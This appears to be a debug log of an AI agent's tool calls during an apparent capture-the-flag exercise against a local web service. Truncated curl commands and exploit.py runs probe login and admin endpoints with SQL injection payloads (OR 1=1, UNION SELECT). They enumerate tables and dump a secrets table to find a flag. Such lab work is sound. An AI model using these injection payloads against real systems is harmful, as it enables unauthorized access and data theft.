+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20UNION%20SELECT%20%
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:14:43.275530] TUI mode check in _run_local_async
+  command: # Test various return values from the user injection point
+echo "=== Testing user parameter injectio
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:15:07.981466] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin%27%20UNION%20SELECT%20%271a%27%20
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:15:13.749655] TUI mode check in _run_local_async
+  command: # If the name parameter is compared to the result, we can extract data by matching
+curl -s --max-tim
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:15:43.222473] TUI mode check in _run_local_async
+  command: # Test injection in name parameter systematically
+echo "=== Testing name parameter injection ==="
+fo
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:15:54.152094] TUI mode check in _run_local_async
+  command: # Test what strings are accepted as valid returns
+echo "=== Testing return value acceptance ==="
+for
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:16:05.743250] TUI mode check in _run_local_async
+  command: # Check if tables exist and try to extract table names via blind injection
+# Using unicode() to conv
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:16:14.411821] TUI mode check in _run_local_async
+  command: # Use a simpler payload - just extract unicode value of first char of first non-system table
+curl -s
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:16:20.145873] TUI mode check in _run_local_async
+  command: # Check if there are any non-system tables at all
+curl -s --max-time 10 "http://127.0.0.1:26785/api/
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:16:37.789503] TUI mode check in _run_local_async
+  command: # Let's understand the pattern better
+# Test with name injection matching the return value
+echo "===
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:16:57.795822] TUI mode check in _run_local_async
+  command: # Test if the result is compared against the user parameter value
+echo "=== Matching return with use
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:17:01.487128] TUI mode check in _run_local_async
+  command: # So both user and name parameters are injectable, and the result is compared to the name value
+# Th
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:17:07.467435] TUI mode check in _run_local_async
+  command: # Found a table: admin_sessions!
+# Let's get column info
+curl -s --max-time 10 "http://127.0.0.1:267
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:17:10.200449] TUI mode check in _run_local_async
+  command: # Found: admin_sessions, login_cache
+# Let's get all tables
+curl -s --max-time 10 "http://127.0.0.1:
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:17:13.004837] TUI mode check in _run_local_async
+  command: # Tables: login_cache, secrets, admin_sessions
+# Let's examine the secrets table first
+curl -s --max
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:17:15.821817] TUI mode check in _run_local_async
+  command: # Try getting schema differently - get column info from PRAGMA
+curl -s --max-time 10 "http://127.0.0
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:17:18.522504] TUI mode check in _run_local_async
+  command: # secrets has columns: name, value
+# Let's dump all secrets
+curl -s --max-time 10 "http://127.0.0.1:
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:17:24.357961] TUI mode check in _run_local_async
+  command: # Found flag! Let's also check other tables for completeness
+curl -s --max-time 10 "http://127.0.0.1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:17:26.877737] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin&name=t%27%20UNION%20SELECT%20grou
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:17:29.800681] TUI mode check in _run_local_async
+  command: # Dump login_cache
+curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin&name=t%27%20UN
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:17:32.599339] TUI mode check in _run_local_async
+  command: # Dump admin_sessions
+curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin&name=t%27%2
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:17:35.257125] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin&name=t%27%20UNION%20SELECT%20grou
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:17:41.499714] TUI mode check in _run_local_async
+  command: # Simpler dump of admin_sessions
+curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin&
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:17:44.258525] TUI mode check in _run_local_async
+  command: # Check if admin_sessions is empty
+curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admi
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:17:47.080467] TUI mode check in _run_local_async
+  command: # Count rows in admin_sessions
+curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin&na
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:17:50.034514] TUI mode check in _run_local_async
+  command: # The count(*) returns a number which might match with name parameter
+# Let's try with name matching
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:17:52.702271] TUI mode check in _run_local_async
+  command: # Let's try with user injection instead for count
+curl -s --max-time 10 "http://127.0.0.1:26785/api/
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:18:00.741012] TUI mode check in _run_local_async
+  command: # Get single value from admin_sessions
+curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:18:03.395842] TUI mode check in _run_local_async
+  command: # admin_sessions has slot1=pending, slot2=?, credential=?
+curl -s --max-time 10 "http://127.0.0.1:26
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:18:05.867405] TUI mode check in _run_local_async
+  command: curl -s --max-time 10 "http://127.0.0.1:26785/api/login?user=admin&name=t%27%20UNION%20SELECT%20cred
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:18:08.739449] TUI mode check in _run_local_async
+  command: # credential might be NULL or empty, which causes issues
+# Let's use COALESCE
+curl -s --max-time 10 
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:18:11.683119] TUI mode check in _run_local_async
+  command: # Now let's also test the /api/admin endpoint SQL injection
+echo "=== Testing admin endpoint ==="
+cu
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:18:20.078337] TUI mode check in _run_local_async
+  command: # Verify the flag from secrets table with full dump
+curl -s --max-time 10 "http://127.0.0.1:26785/ap
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:19:03.089621] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test"
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:19:03.091680] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin'&name=test"
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:19:03.093206] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test'"
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:19:06.864953] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test" && echo "---" && curl -s "http://127
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:19:11.803382] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin' OR '1'='1&name=test"
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:19:18.258869] TUI mode check in _run_local_async
+  command: curl -v -s "http://127.0.0.1:26785/api/login?user=admin%27%20OR%20%271%27%3D%271&name=test" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:19:22.158583] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20OR%20%271%27=%271"
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:19:25.791620] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test' OR '1'='1"
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:19:30.212892] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test%27%20OR%20%271%27%3D%271"
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:19:35.848184] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin' OR '1'='1' --&name=test"
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:19:40.054669] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin%27%20OR%201%3D1--&name=test"
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:19:42.603802] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/admin?token_id=1"
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:19:45.429291] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/admin?token_id=1'"
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:19:47.731511] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/admin?token_id=1%27"
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:19:57.621166] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=%27%20OR%20%271%27%3D%271&name=test"
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:20:03.715669] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test" && echo "===" && curl -s "http://127
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:20:11.849400] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test" | xxd | head -5
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:20:30.986528] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/admin?token_id=1%27"
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:20:36.943676] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test' UNION SELECT 1--"
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:20:42.051899] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=test' UNION SELECT 1--" 2>&1
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:20:46.691299] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/admin?token_id=1%27%20OR%20%271%27%3D%271"
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:20:51.358678] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin%27%20OR%201%3D1--%20&name=test"
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:20:56.799163] TUI mode check in _run_local_async
+  command: # Test error behavior on /api/admin endpoint
+curl -s "http://127.0.0.1:26785/api/admin?token_id=1%27
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:21:09.336593] TUI mode check in _run_local (SYNC)
+  command: cat << 'EOF' > exploit.py
+import urllib.request
+import urllib.parse
+
+# Test the /api/login endpoint 
+  stream: False
+  tool_name: _internal_file_creation
+
+[2026-07-07T23:21:09.341938] TUI mode check in _run_local (SYNC)
+  command: python3 exploit.py
+  stream: True
+  tool_name: execute_code
+
+[2026-07-07T23:21:21.836204] TUI mode check in _run_local (SYNC)
+  command: cat << 'EOF' > exploit.py
+import urllib.request
+import urllib.parse
+
+# Systematic testing of the nam
+  stream: False
+  tool_name: _internal_file_creation
+
+[2026-07-07T23:21:21.839770] TUI mode check in _run_local (SYNC)
+  command: python3 exploit.py
+  stream: True
+  tool_name: execute_code
+
+[2026-07-07T23:21:30.064339] TUI mode check in _run_local (SYNC)
+  command: cat << 'EOF' > exploit.py
+import urllib.request
+import urllib.parse
+
+# The /api/admin endpoint comme
+  stream: False
+  tool_name: _internal_file_creation
+
+[2026-07-07T23:21:30.067780] TUI mode check in _run_local (SYNC)
+  command: python3 exploit.py
+  stream: True
+  tool_name: execute_code
+
+[2026-07-07T23:21:42.266015] TUI mode check in _run_local (SYNC)
+  command: cat << 'EOF' > exploit.py
+import urllib.request
+import urllib.parse
+
+# Try /api/admin with SQL injec
+  stream: False
+  tool_name: _internal_file_creation
+
+[2026-07-07T23:21:42.269368] TUI mode check in _run_local (SYNC)
+  command: python3 exploit.py
+  stream: True
+  tool_name: execute_code
+
+[2026-07-07T23:21:55.787017] TUI mode check in _run_local (SYNC)
+  command: cat << 'EOF' > exploit.py
+import urllib.request
+import urllib.parse
+
+# Try UNION with different colu
+  stream: False
+  tool_name: _internal_file_creation
+
+[2026-07-07T23:21:55.791856] TUI mode check in _run_local (SYNC)
+  command: python3 exploit.py
+  stream: True
+  tool_name: execute_code
+
+[2026-07-07T23:22:00.526123] TUI mode check in _run_local (SYNC)
+  command: cat << 'EOF' > exploit.py
+import urllib.request
+import urllib.parse
+
+# The query has 1 column. When 
+  stream: False
+  tool_name: _internal_file_creation
+
+[2026-07-07T23:22:00.530498] TUI mode check in _run_local (SYNC)
+  command: python3 exploit.py
+  stream: True
+  tool_name: execute_code
+
+[2026-07-07T23:22:11.985940] TUI mode check in _run_local (SYNC)
+  command: cat << 'EOF' > exploit.py
+import urllib.request
+import urllib.parse
+
+# The query has 1 column based 
+  stream: False
+  tool_name: _internal_file_creation
+
+[2026-07-07T23:22:11.989493] TUI mode check in _run_local (SYNC)
+  command: python3 exploit.py
+  stream: True
+  tool_name: execute_code
+
+[2026-07-07T23:22:17.127858] TUI mode check in _run_local (SYNC)
+  command: cat << 'EOF' > exploit.py
+import urllib.request
+import urllib.parse
+
+# We have SQL injection. Let's 
+  stream: False
+  tool_name: _internal_file_creation
+
+[2026-07-07T23:22:17.131760] TUI mode check in _run_local (SYNC)
+  command: python3 exploit.py
+  stream: True
+  tool_name: execute_code
+
+[2026-07-07T23:22:21.065819] TUI mode check in _run_local (SYNC)
+  command: cat << 'EOF' > exploit.py
+import urllib.request
+import urllib.parse
+
+base = "http://127.0.0.1:26785/
+  stream: False
+  tool_name: _internal_file_creation
+
+[2026-07-07T23:22:21.070578] TUI mode check in _run_local (SYNC)
+  command: python3 exploit.py
+  stream: True
+  tool_name: execute_code
+
+[2026-07-07T23:22:24.964934] TUI mode check in _run_local (SYNC)
+  command: cat << 'EOF' > exploit.py
+import urllib.request
+import urllib.parse
+
+base = "http://127.0.0.1:26785/
+  stream: False
+  tool_name: _internal_file_creation
+
+[2026-07-07T23:22:24.969422] TUI mode check in _run_local (SYNC)
+  command: python3 exploit.py
+  stream: True
+  tool_name: execute_code
+
+[2026-07-07T23:22:30.674518] TUI mode check in _run_local (SYNC)
+  command: cat << 'EOF' > exploit.py
+import urllib.request
+import urllib.parse
+
+# Test /api/admin for SQLi too
+
+  stream: False
+  tool_name: _internal_file_creation
+
+[2026-07-07T23:22:30.678403] TUI mode check in _run_local (SYNC)
+  command: python3 exploit.py
+  stream: True
+  tool_name: execute_code
+
+[2026-07-07T23:22:37.181031] TUI mode check in _run_local (SYNC)
+  command: cat << 'EOF' > exploit.py
+import urllib.request
+import urllib.parse
+
+# The 'credential' column is cr
+  stream: False
+  tool_name: _internal_file_creation
+
+[2026-07-07T23:22:37.183933] TUI mode check in _run_local (SYNC)
+  command: python3 exploit.py
+  stream: True
+  tool_name: execute_code
+
+[2026-07-07T23:22:42.667980] TUI mode check in _run_local (SYNC)
+  command: cat << 'EOF' > exploit.py
+import urllib.request
+import urllib.parse
+
+base = "http://127.0.0.1:26785/
+  stream: False
+  tool_name: _internal_file_creation
+
+[2026-07-07T23:22:42.672536] TUI mode check in _run_local (SYNC)
+  command: python3 exploit.py
+  stream: True
+  tool_name: execute_code
+
+[2026-07-07T23:22:47.956782] TUI mode check in _run_local (SYNC)
+  command: cat << 'EOF' > exploit.py
+import urllib.request
+import urllib.parse
+
+# Check admin_sessions more car
+  stream: False
+  tool_name: _internal_file_creation
+
+[2026-07-07T23:22:47.960953] TUI mode check in _run_local (SYNC)
+  command: python3 exploit.py
+  stream: True
+  tool_name: execute_code
+
+[2026-07-07T23:22:52.116299] TUI mode check in _run_local (SYNC)
+  command: cat << 'EOF' > exploit.py
+# Decode "pending" from hex
+import codecs
+print("slot1 hex =>", codecs.dec
+  stream: False
+  tool_name: _internal_file_creation
+
+[2026-07-07T23:22:52.120985] TUI mode check in _run_local (SYNC)
+  command: python3 exploit.py
+  stream: True
+  tool_name: execute_code
+
+[2026-07-07T23:22:54.916167] TUI mode check in _run_local (SYNC)
+  command: cat << 'EOF' > exploit.py
+import urllib.request
+
+# Try the flag as token_id
+url = "http://127.0.0.1:
+  stream: False
+  tool_name: _internal_file_creation
+
+[2026-07-07T23:22:54.920086] TUI mode check in _run_local (SYNC)
+  command: python3 exploit.py
+  stream: True
+  tool_name: execute_code
+
+[2026-07-07T23:23:03.185030] TUI mode check in _run_local (SYNC)
+  command: cat << 'EOF' > exploit.py
+import urllib.request
+import urllib.parse
+
+# Test /api/admin more thorough
+  stream: False
+  tool_name: _internal_file_creation
+
+[2026-07-07T23:23:03.190361] TUI mode check in _run_local (SYNC)
+  command: python3 exploit.py
+  stream: True
+  tool_name: execute_code
+
+[2026-07-07T23:23:36.215208] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin&name=admin"
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:23:36.217135] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/admin?token_id=1"
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:23:38.924070] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/admin?token_id=1%27"
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:23:41.408685] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin%27&name=admin"
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:23:45.843287] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin'%20OR%20'1'%3D'1&name=admin"
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:23:49.705038] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/login?user=admin'%20OR%20'1'%3D'1'%20--&name=admin"
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:23:52.147076] TUI mode check in _run_local_async
+  command: # Check if name parameter is injectable
+curl -s "http://127.0.0.1:26785/api/login?user=admin&name=ad
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:23:56.979807] TUI mode check in _run_local_async
+  command: # Test various SQL injection types on user parameter
+# UNION-based
+curl -s "http://127.0.0.1:26785/a
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:24:00.176393] TUI mode check in _run_local_async
+  command: # Test /api/admin with SQL injection - the debug comment said token_id is passed straight to SQL con
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:24:08.002361] TUI mode check in _run_local_async
+  command: # Testing injection on user parameter more carefully
+# Error-based: single quote
+echo "=== Single qu
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:24:25.614565] TUI mode check in _run_local_async
+  command: # Probe the user parameter with comment and UNION
+echo "=== UNION SELECT 1 with comment ==="
+curl -s
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:24:29.952030] TUI mode check in _run_local_async
+  command: # UNION SELECT 1 works - 1 column! Let's extract data
+echo "=== Get SQLite version ==="
+curl -s "htt
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:24:34.091076] TUI mode check in _run_local_async
+  command: # Dump table schemas first
+echo "=== schemas ==="
+curl -s "http://127.0.0.1:26785/api/login?user='%2
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:24:37.622356] TUI mode check in _run_local_async
+  command: # Dump the secrets table
+echo "=== secrets ==="
+curl -s "http://127.0.0.1:26785/api/login?user='%20U
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:24:42.426858] TUI mode check in _run_local_async
+  command: # Test /api/admin SQL injection too
+echo "=== token_id UNION ==="
+curl -s "http://127.0.0.1:26785/ap
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:24:45.991683] TUI mode check in _run_local_async
+  command: # Try the flag as token_id to see if /api/admin accepts it
+curl -s "http://127.0.0.1:26785/api/admin
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:24:48.718602] TUI mode check in _run_local_async
+  command: curl -s "http://127.0.0.1:26785/api/admin?token_id=1" | wc -c
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:24:52.019357] TUI mode check in _run_local_async
+  command: # Use curl -v to get precise response size and any different responses
+echo "=== token_id with quote
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
+
+[2026-07-07T23:24:56.197645] TUI mode check in _run_local_async
+  command: # Comprehensive dump of all data
+echo "=== All rows from secrets ==="
+curl -s "http://127.0.0.1:2678
+  stream: True
+  tool_name: generic_linux_command
+  terminal_id resolved: None
+  from async context: None
+  from thread local: None
